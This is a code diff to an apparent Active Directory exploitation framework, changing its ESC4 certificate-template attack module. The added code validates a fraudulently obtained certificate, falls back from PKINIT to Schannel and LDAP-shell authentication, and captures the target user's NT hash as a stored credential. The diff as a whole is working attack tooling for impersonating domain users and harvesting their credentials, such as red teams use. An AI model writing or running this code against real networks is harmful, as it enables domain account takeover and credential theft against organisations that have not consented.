@@ -57,6 +57,7 @@ from winxploit.core.module_result import (
     ModuleResult,
 )
 from winxploit.modules.ad.adcs.certipy_wrapper import CertipyWrapper
+from winxploit.utils.locale import sanitize_command_arg
 
 
 class ESC4Module(BaseModule):
@@ -306,10 +307,27 @@ class ESC4Module(BaseModule):
                 output_lines.append("")
 
             # ------------------------------------------------------------------
-            # Step 4: Authenticate with certificate
+            # Step 4: Validate and authenticate with certificate
             # ------------------------------------------------------------------
             if req_result.success and req_result.pfx_path:
-                output_lines.append("[*] Step 4: Authenticating via PKINIT ...")
+                output_lines.append("[*] Step 4: Validating obtained certificate ...")
+                pfx_check = CertipyWrapper.validate_pfx(req_result.pfx_path)
+                if pfx_check.errors:
+                    for err in pfx_check.errors:
+                        output_lines.append(f"[!] PFX validation: {err}")
+                if pfx_check.key_size:
+                    output_lines.append(
+                        f"[*]   Key: {pfx_check.key_type} {pfx_check.key_size} bits"
+                    )
+                if pfx_check.expired:
+                    output_lines.append("[!] WARNING: Certificate is expired")
+                if pfx_check.weak_key:
+                    output_lines.append(
+                        f"[!] WARNING: Key size {pfx_check.key_size} bits is below 2048"
+                    )
+                output_lines.append("")
+
+                output_lines.append("[*] Step 5: Authenticating via PKINIT ...")
                 auth_result = await wrapper.auth(
                     session,
                     pfx=req_result.pfx_path,
@@ -336,7 +354,33 @@ class ESC4Module(BaseModule):
                             description=f"Kerberos TGT for {target_user}",
                         ))
                 else:
-                    output_lines.append("[-] PKINIT authentication failed")
+                    output_lines.append(
+                        "[-] PKINIT failed -- attempting fallback authentication ..."
+                    )
+                    # Try Schannel / LDAP shell fallback
+                    fallback_result = await wrapper._try_schannel_auth(
+                        session, req_result.pfx_path, auth_result
+                    )
+                    if not fallback_result.success:
+                        fallback_result = await wrapper._try_ldap_shell_auth(
+                            session, req_result.pfx_path, fallback_result
+                        )
+                    if fallback_result.success:
+                        output_lines.append("[+] Fallback authentication succeeded!")
+                        auth_result = fallback_result
+                        if auth_result.nt_hash:
+                            output_lines.append(
+                                f"[+]   NT hash: {auth_result.nt_hash}"
+                            )
+                            credentials.append(CredentialInfo(
+                                cred_type="ntlm_hash",
+                                domain=domain,
+                                username=auth_result.username or target_user,
+                                value=auth_result.nt_hash,
+                                source=f"ESC4 Schannel/LDAP fallback via '{template_name}'",
+                            ))
+                    else:
+                        output_lines.append("[-] All authentication methods failed")
 
             # Summary
             output_lines.append("")
@@ -402,10 +446,25 @@ class ESC4Module(BaseModule):
             return False
 
     def _build_wrapper(self) -> CertipyWrapper:
+        """Construct a CertipyWrapper with input validation."""
+        target = self.get_option("RHOST")
+        domain = self.get_option("DOMAIN")
+        username = self.get_option("USERNAME")
+        password = self.get_option("PASSWORD")
+        ntlm_hash = self.get_option("NTLM_HASH")
+
+        sanitize_command_arg(target)
+        sanitize_command_arg(domain)
+        sanitize_command_arg(username)
+        if password:
+            sanitize_command_arg(password)
+        if ntlm_hash:
+            sanitize_command_arg(ntlm_hash)
+
         return CertipyWrapper(
-            target=self.get_option("RHOST"),
-            domain=self.get_option("DOMAIN"),
-            username=self.get_option("USERNAME"),
-            password=self.get_option("PASSWORD"),
-            ntlm_hash=self.get_option("NTLM_HASH"),
+            target=target,
+            domain=domain,
+            username=username,
+            password=password,
+            ntlm_hash=ntlm_hash,
         )
